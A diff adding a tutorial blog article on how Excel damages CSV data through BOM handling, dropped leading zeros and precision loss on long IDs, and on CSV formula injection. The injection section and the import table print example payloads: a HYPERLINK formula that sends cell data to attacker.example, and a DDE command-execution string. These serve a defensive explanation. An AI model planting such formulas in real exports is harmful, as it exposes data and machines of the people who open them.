@@ -1,0 +1,101 @@
+---
+title: "Fixing UTF-8 BOM, Leading Zeros, and Long ID Damage in Excel CSVs"
+description: "Stop Excel from mangling exported CSV data: when to write a UTF-8 BOM, how to keep 007 as text, and why 16-digit IDs lose their last digits."
+pubDate: 2026-12-10
+author: ananya-iyer
+relatedTools: ["nested-json-to-csv", "json-formatter"]
+tags: ["csv", "excel", "utf-8", "data-ops"]
+howToSteps:
+  - "Export the CSV with a UTF-8 BOM if the file goes to Excel, and without one if it goes to a database or pandas."
+  - "Enable the Excel text guard so zero-padded strings such as 007 and digit strings over 15 characters are written as text."
+  - "Open the file with Data > From Text/CSV and set the affected columns to Text if you need a permanent fix inside a workbook."
+faqs:
+  - question: "Should a CSV have a UTF-8 BOM or not?"
+    answer: "Add the BOM for Excel on Windows, which otherwise reads the file in the system code page and shows mojibake for accented or CJK text. Leave it out for PostgreSQL COPY, MySQL LOAD DATA, and pandas, where the BOM becomes part of the first column name."
+  - question: "How do I stop Excel turning 007 into 7?"
+    answer: "Write the value as =\"007\" in the CSV, which Excel evaluates as text, or import through Data > From Text/CSV and set the column type to Text. Turning the cell into a number first and reformatting it afterwards cannot restore a zero the parser already removed."
+  - question: "Why does an 18-digit order ID end in zeros after import?"
+    answer: "Spreadsheets store numbers as IEEE-754 doubles, which keep about 15 significant digits. Digits past the fifteenth are replaced with zeros, and the same rounding happens earlier if the JSON parser already read the ID as a number."
+  - question: "Does the =\"007\" trick work in every spreadsheet app?"
+    answer: "It works in Excel and LibreOffice. Google Sheets also evaluates it, so the cell shows 007. A database import or pandas will keep the literal formula text, which is why the guard is a toggle rather than a fixed behaviour."
+---
+import ToolCallout from "@/components/ToolCallout.astro";
+
+Excel does not read a CSV as text: it guesses a type per column, and the guess destroys leading zeros, long numeric IDs, and non-ASCII text. Write a UTF-8 BOM when the file is going to Excel, wrap zero-padded values as text, and leave both off when the file feeds a database.
+
+<ToolCallout slug="nested-json-to-csv" />
+
+## What Excel does to each value on import
+
+| Source value in CSV | What Excel shows | Cause | Fix at export time |
+| --- | --- | --- | --- |
+| `007` | `7` | Column guessed as number | `="007"` or a Text import |
+| `0123-45` | `0123-45` | Hyphen keeps it text | none |
+| `1234567890123456789` | `1234567890123450000` | 15 significant digits in a double | `="1234567890123456789"` |
+| `2026-12-09T10:15:30+05:30` | a date, time zone dropped | ISO date auto-detection | prefix with `'` or import as Text |
+| `1e5` | `100000` | Scientific notation is a number | quote it as text |
+| `São Paulo` | `SÃ£o Paulo` | file read as Windows-1252 | UTF-8 BOM |
+| `नमस्ते` | garbled Devanagari | same code page mismatch | UTF-8 BOM |
+| `=cmd\|'/c calc'!A0` | a formula, or a blocked-content warning | formula evaluation | leading apostrophe |
+
+Two of those rows are unrecoverable after import. Once Excel has stored `1234567890123450000`, no formatting restores the original digits, and once the text is decoded with the wrong code page, the accented characters are gone. Both problems must be fixed in the file, not in the workbook.
+
+## The BOM is a switch, not an improvement
+
+The UTF-8 BOM is three bytes, `EF BB BF`, at the start of the file. Excel on Windows uses it to detect UTF-8; without it, the file is read in the system code page.
+
+The same three bytes break a database import:
+
+```sql
+COPY orders (order_id, customer_name) FROM '/tmp/orders.csv' WITH (FORMAT csv, HEADER true);
+-- column "order_id" of relation "orders" does not exist
+```
+
+PostgreSQL reads the BOM as the first character of the header field, so the column name becomes `\uFEFForder_id` and the mapping fails. MySQL `LOAD DATA` shows the same symptom. pandas parses it, but you must pass `encoding="utf-8-sig"` or the first column name carries the marker.
+
+Rule of thumb: BOM on for a person opening the file in Excel, BOM off for a machine reading it.
+
+## Leading zeros: what actually works
+
+Three fixes exist, and only one survives a plain save:
+
+1. **`="007"` in the CSV.** Excel evaluates the cell as a text formula and shows `007`. It works in Excel and LibreOffice, and the value survives a save. Downside: the field now contains a formula, and CSV readers that do not evaluate formulas show the literal `="007"`.
+2. **A leading apostrophe, `'007`.** Excel treats the rest of the cell as text. In a CSV the apostrophe is often written into the cell instead of being treated as a prefix, depending on the import path.
+3. **Data > From Text/CSV with the column set to Text.** The cleanest fix, but it requires a person to click through the import every time.
+
+For repeatable exports, option 1 is the one to automate, which is why the flattener has a "Keep leading zeros" toggle next to the delimiter setting. Turn it off the moment the same file feeds a database, because `="007"` is not an integer.
+
+## Formula injection is a security problem, not cosmetics
+
+A CSV cell that begins with `=`, `+`, `-`, or `@` is a formula invitation. A support export containing a customer name of `=HYPERLINK("http://attacker.example/?d="&A1,"Click")` becomes an exfiltration path when an analyst opens the file and clicks the link. The same trick with `=cmd|'/c calc'!A0` is the classic command-execution payload for DDE-enabled spreadsheets.
+
+The standard mitigation is a leading apostrophe on text cells that start with those characters, which keeps the value visible but inert. Numbers must be excluded: `-5` is a number, not a formula, and prefixing it produces a text cell that breaks any SUM.
+
+## A repeatable checklist before you send the file
+
+- Destination is Excel on Windows: BOM on, CRLF line endings, comma or semicolon per locale.
+- Destination is PostgreSQL, MySQL, or pandas: BOM off, LF line endings, no `="..."` wrappers.
+- Column holds identifiers, postal codes, phone numbers, or SKUs: keep the text guard on.
+- Column holds free text from users: keep the formula guard on.
+- Column holds dates: send ISO 8601 and convert inside the workbook, not at export.
+- Sum any amount column once, and confirm the row grain matches the total.
+
+If the payload is still nested when you reach this checklist, flatten it first with the [Nested JSON to CSV Flattener](/tools/nested-json-to-csv), and if the export needs inspection before conversion, open it in the [JSON Formatter & Validator](/tools/json-formatter).
+
+## Frequently asked questions
+
+### Should a CSV have a UTF-8 BOM or not?
+
+Add it for Excel on Windows, remove it for database and pandas imports. The BOM fixes accented and CJK text in Excel and corrupts the first header field everywhere else.
+
+### How do I stop Excel turning 007 into 7?
+
+Export the value as `="007"`, or import through Data > From Text/CSV with the column typed as Text. Reformatting the cell afterwards cannot restore a zero that was already dropped.
+
+### Why does an 18-digit order ID end in zeros after import?
+
+Spreadsheets store numbers as doubles, which keep about 15 significant digits. The digits past that point become zeros, and a JSON parser can cause the same damage earlier if the ID was read as a number.
+
+### Does the ="007" trick work in every spreadsheet app?
+
+Excel and LibreOffice evaluate it and show `007`. Google Sheets does the same. A database import keeps the literal text, so disable the guard when the file is not going to a spreadsheet.
